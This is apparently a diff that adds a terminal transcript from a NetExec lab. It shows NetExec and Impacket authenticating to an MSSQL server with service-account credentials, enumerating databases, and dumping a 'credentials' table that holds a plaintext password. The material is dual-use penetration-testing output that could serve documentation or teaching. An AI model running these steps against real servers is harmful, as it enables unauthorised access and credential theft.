@@ -1,0 +1,31 @@
+$ nxc mssql 10.1.175.26 -u "sqlsvc" -p "letme1n"
+MSSQL                    10.1.175.26     1433   SQL01            [*] Windows 10 / Server 2016 Build 14393 (2022 RTM 16.0.1000) (name:SQL01) (domain:netexec.lab) (EncryptionReq:False) 
+MSSQL                    10.1.175.26     1433   SQL01            [+] netexec.lab\sqlsvc:letme1n 
+
+$ impacket-mssqlclient netexec.lab/sqlsvc:letme1n@10.1.175.26 -windows-auth
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(sql01): Line 1: Changed database context to 'master'.
+[*] INFO(sql01): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server 2022 RTM (16.0.1000)
+[!] Press help for extra shell commands
+SQL (netexec\sqlsvc  guest@master)> name     is_trustworthy_on   
+------   -----------------   
+master                   0   
+tempdb                   0   
+model                    0   
+msdb                     1   
+users                    0   
+SQL (netexec\sqlsvc  guest@master)> ENVCHANGE(DATABASE): Old Value: master, New Value: users
+INFO(sql01): Line 1: Changed database context to 'users'.
+SQL (netexec\sqlsvc  netexec\sqlsvc@users)> name          
+-----------   
+credentials   
+SQL (netexec\sqlsvc  netexec\sqlsvc@users)> username       password                
+------------   ---------------------   
+b'benjaminm'   b'w5gzI6&xx%aBqZC^GZ'   
+SQL (netexec\sqlsvc  netexec\sqlsvc@users)> 
